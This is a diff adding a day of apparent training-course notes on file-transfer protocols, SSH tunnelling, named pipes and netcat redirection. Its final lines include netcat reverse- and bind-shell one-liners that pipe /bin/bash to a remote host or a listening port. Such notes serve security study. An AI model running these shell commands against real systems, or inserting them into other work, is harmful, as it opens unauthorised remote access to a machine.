@@ -243,3 +243,27 @@ s.sendto(packet, (dst_ip, 0))
 > single source scan vs distributed  
 > nmap and netcat  
 ## afternoon  
+# Day 5  
+## morning  
+### data transfer, movement and redirection  
+> TFTP, FTP (active or passive), SFTP, SCP  
+> TFTP, UDP, simple, unsafe, no terminal, bootp, fast  
+> FTP, tcp 20/21, authentication, validation, insecure by default, has a filesystem  
+> SFTP, tcp port 22, symmetric and asymmetric encryption, FTP thru ssh, interactive terminal  
+> FTPS, tcp 443, SSL/TLS encryption, terminal  
+> curl ftp://IP:PORT >  
+> scp, tcp 22, noninteractive, secure  
+> download = scp user@remoteIP:file /destination  
+> upload = scp file user@remoteIP:/destination  
+> scp -P PORT to use a different port  
+> ssh user@remoteIP -L PORT:localhost:22 -NT to open tunnel  
+> scp -P PORT user@localhost:file /destination  
+### redirection  
+> mknod PIPER p, makes a named pipe  
+> can be referenced by more than one process, has an assigned location, persistent  
+> Listener = nc -lp PORT <> file, Client = nc IP PORT <> file  
+> nc -lp PORT > PIPE | nc -lp PORT < PIPE  
+> nc -c /bin/bash IP PORT, /bin/bash | nc IP PORT  
+> nc -lp PORT -vvv
+> nc -lp PORT -e /bin/bash  
+## afternoon  
